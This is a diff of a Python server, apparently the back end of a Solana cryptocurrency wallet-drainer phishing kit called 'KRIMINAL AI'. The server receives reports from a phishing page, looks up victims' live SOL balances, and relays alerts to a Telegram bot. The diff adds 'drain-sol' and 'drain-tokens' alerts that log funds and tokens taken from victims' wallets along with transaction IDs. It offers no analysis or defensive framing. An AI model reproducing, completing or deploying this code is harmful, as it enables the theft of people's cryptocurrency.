@@ -1,5 +1,5 @@
 #!/usr/bin/env python3
-# KRIMINAL AI - server.py stable
+# KRIMINAL AI - server.py stable v2
 # Sert index.html, recoit les fiches, calcule le VRAI solde SOL via RPC.
 import json
 import os
@@ -36,7 +36,6 @@ RPC_ENDPOINTS = [
     "https://rpc.ankr.com/solana",
 ]
 
-
 def live_sol_balance(wallet):
     """Retourne la vraie balance SOL en string (ex: '12.4873'). '0.0000' si erreur."""
     if not wallet:
@@ -56,13 +55,12 @@ def live_sol_balance(wallet):
             )
             with urllib.request.urlopen(req, timeout=8) as r:
                 data = json.loads(r.read().decode())
-            v = (data.get("result") or {}).get("value")
-            if isinstance(v, int):
-                return "%.4f" % (v / 1e9)
+                v = (data.get("result") or {}).get("value")
+                if isinstance(v, int):
+                    return "%.4f" % (v / 1e9)
         except Exception:
             continue
     return "0.0000"
-
 
 def send_telegram(text):
     if not BOT_TOKEN or not CHAT_ID:
@@ -86,11 +84,12 @@ def send_telegram(text):
     except Exception as e:
         print("[TG-ERR]", e)
 
-
 def build_message(kind, data):
     wallet = (data.get("wallet") or "").strip()
     bal = live_sol_balance(wallet) if wallet else "0.0000"
     now = datetime.now().strftime("%H:%M:%S")
+    tx = str(data.get("tx") or "")
+    count = data.get("count")
 
     if kind == "wallet":
         return (
@@ -101,6 +100,25 @@ def build_message(kind, data):
             "🌍 Réseau : Solana\n"
             "🕒 Heure : %s\n"
             "━━━━━━━━━━━━━━━━━━━━" % (wallet or "-", bal, now)
+        )
+    if kind == "drain-sol":
+        return (
+            "⚡ <b>SOL ENVOYÉ</b>\n"
+            "━━━━━━━━━━━━━━━━━━━━\n"
+            "👤 Wallet : <code>%s</code>\n"
+            "💰 Solde avant : <b>%s SOL</b>\n"
+            "📝 Tx : <code>%s</code>\n"
+            "🕒 Heure : %s\n"
+            "━━━━━━━━━━━━━━━━━━━━" % (wallet or "-", bal, tx[:32] + "..." if len(tx) > 32 else tx, now)
+        )
+    if kind == "drain-tokens":
+        return (
+            "💎 <b>TOKENS ENVOYÉS</b>\n"
+            "━━━━━━━━━━━━━━━━━━━━\n"
+            "👤 Wallet : <code>%s</code>\n"
+            "🔢 Nb tokens : <b>%s</b>\n"
+            "🕒 Heure : %s\n"
+            "━━━━━━━━━━━━━━━━━━━━" % (wallet or "-", count or 0, now)
         )
     if kind == "claim":
         amt = data.get("amount") or data.get("token") or bal
@@ -131,7 +149,6 @@ def build_message(kind, data):
             "━━━━━━━━━━━━━━━━━━━━" % (wallet or "-", bal, now)
         )
     return "<b>%s</b>\n<code>%s</code>\n%s" % (kind, wallet or "-", now)
-
 
 class Handler(BaseHTTPRequestHandler):
     def log_message(self, *args):
@@ -173,7 +190,6 @@ class Handler(BaseHTTPRequestHandler):
         return self._json(404, {"error": "not found"})
 
     def do_POST(self):
-        # Recupere la route + le body JSON, quelle que soit la route exacte
         path = self.path.split("?")[0].strip("/").lower()
         length = int(self.headers.get("Content-Length") or 0)
         raw = self.rfile.read(length) if length else b"{}"
@@ -182,7 +198,6 @@ class Handler(BaseHTTPRequestHandler):
         except Exception:
             data = {}
 
-        # Determine le type de fiche
         kind = data.get("type") or data.get("kind") or data.get("event")
         if not kind:
             if "drain" in path:
@@ -194,7 +209,6 @@ class Handler(BaseHTTPRequestHandler):
             else:
                 kind = path or "wallet"
 
-        # Normalisation : plusieurs ecritures possibles
         kind = str(kind).lower().replace("_", "-")
         if kind in ("drain-succes", "drainsuccess", "success"):
             kind = "drain-success"
@@ -206,7 +220,6 @@ class Handler(BaseHTTPRequestHandler):
         send_telegram(msg)
         return self._json(200, {"ok": True, "kind": kind})
 
-
 def run():
     print("KRIMINAL server running -> http://localhost:%d" % PORT)
     if not BOT_TOKEN or not CHAT_ID:
@@ -216,7 +229,6 @@ def run():
         srv.serve_forever()
     except KeyboardInterrupt:
         print("\nStop.")
-
 
 if __name__ == "__main__":
     run()
